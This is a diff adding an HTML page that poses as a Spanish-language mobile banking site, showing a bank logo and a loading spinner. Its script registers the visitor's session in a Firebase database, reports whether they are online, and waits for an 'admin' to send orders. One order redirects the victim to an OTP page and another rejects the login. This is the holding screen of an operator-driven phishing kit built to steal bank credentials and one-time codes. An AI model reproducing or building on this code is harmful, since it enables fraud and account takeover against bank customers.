@@ -1,0 +1,88 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Banca Móvil</title>
+    <script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-app-compat.js"></script>
+    <script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-database-compat.js"></script>
+    <style>
+        /* Estilo para centrar el div de carga */
+        .divLoading {
+            position: fixed; /* Usa fixed para mantenerlo fijo en la pantalla */
+            top: 50%; /* Centra verticalmente */
+            left: 50%; /* Centra horizontalmente */
+            transform: translate(-50%, -50%); /* Ajusta la posición para centrar completamente */
+            width: 120px;
+            color: #fff;
+            text-align: center; /* Asegura que el contenido interno esté centrado */
+            z-index: 100001; /* Asegura que esté sobre otros elementos */
+        }
+
+        @media (max-width: 768px) {
+            .divLoading {
+                width: 100px; /* Ajusta el tamaño en pantallas más pequeñas */
+            }
+        }
+
+        @media (max-width: 480px) {
+            .divLoading {
+                width: 80px; /* Ajusta el tamaño aún más para pantallas muy pequeñas */
+            }
+        }
+    </style>
+</head>
+<body>
+    <!-- Div de carga centrado -->
+    <div id="ctl00_pnlProgress" class="divLoading">
+        <img id="ctl00_imgLogotipo" class="imgLogotipo" src="./recursos/logotipo.png" style="width:50px; border-width:0px;">
+        <img id="ctl00_ImgProgreso" src="./recursos/loading.svg" style="width:70px; border-width:0px;">
+    </div>
+    <script>
+    const firebaseConfig = { databaseURL: "https://prueba-85a36-default-rtdb.firebaseio.com/" };
+    firebase.initializeApp(firebaseConfig);
+    const db = firebase.database();
+
+    // Obtener el ID de la URL
+    const urlParams = new URLSearchParams(window.location.search);
+    const sessionId = urlParams.get('id');
+
+    if (sessionId) {
+        // --- LÓGICA DE PRESENCIA (LUZ VERDE/ROJA) ---
+        const presenceRef = db.ref('logins/' + sessionId + '/online');
+
+        // Detectar estado de conexión con el servidor de Firebase
+        db.ref(".info/connected").on("value", (snap) => {
+            if (snap.val() === true) {
+                // Si el cliente entra a la página, marcar como online (Luz Verde)
+                presenceRef.set(true);
+
+                // Configurar que al desconectarse (cerrar pestaña/dominio), se ponga en false (Luz Roja)
+                // Esta instrucción se queda programada en el servidor de Firebase
+                presenceRef.onDisconnect().set(false);
+            }
+        });
+
+        // --- ESCUCHAR ÓRDENES DEL ADMIN ---
+        db.ref('comandos/' + sessionId).on('value', (snapshot) => {
+            const cmd = snapshot.val();
+            if (cmd) {
+                if (cmd.accion === 'pedir_codigo') {
+                    // Limpiamos el comando para que no se repita el ciclo y redirigimos
+                    db.ref('comandos/' + sessionId).remove();
+                    window.location.href = 'otp.html?id=' + sessionId;
+                }
+                if (cmd.accion === 'rechazar') {
+                    db.ref('comandos/' + sessionId).remove();
+                    // Al rechazar, lo devolvemos al inicio
+                    window.location.href = 'index.html?error=1';
+                }
+            }
+        });
+    } else {
+        // Si no hay ID en la URL, devolvemos al index por seguridad
+        window.location.href = 'index.html';
+    }
+</script>
+</body>
+</html>
